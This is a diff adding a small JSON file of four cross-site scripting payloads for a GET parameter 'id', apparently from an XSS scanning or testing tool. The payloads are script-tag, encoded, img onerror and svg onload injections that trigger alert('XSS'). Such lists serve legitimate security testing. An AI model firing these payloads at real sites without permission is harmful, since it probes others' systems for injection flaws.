@@ -1,0 +1,38 @@
+[
+  {
+    "parameter": "id",
+    "method": "GET",
+    "payload": "<script>alert('XSS')</script>",
+    "context": "direct reflection",
+    "filtering": "some",
+    "confidence": "medium",
+    "category": "basic"
+  },
+  {
+    "parameter": "id",
+    "method": "GET",
+    "payload": "&lt;script&gt;alert('XSS')&lt;/script&gt;",
+    "context": "direct reflection",
+    "filtering": "some",
+    "confidence": "medium",
+    "category": "encoded"
+  },
+  {
+    "parameter": "id",
+    "method": "GET",
+    "payload": "<img src=x onerror=alert('XSS')>",
+    "context": "direct reflection",
+    "filtering": "some",
+    "confidence": "medium",
+    "category": "event_handlers"
+  },
+  {
+    "parameter": "id",
+    "method": "GET",
+    "payload": "<svg onload=alert('XSS')>",
+    "context": "direct reflection",
+    "filtering": "some",
+    "confidence": "medium",
+    "category": "svg"
+  }
+]
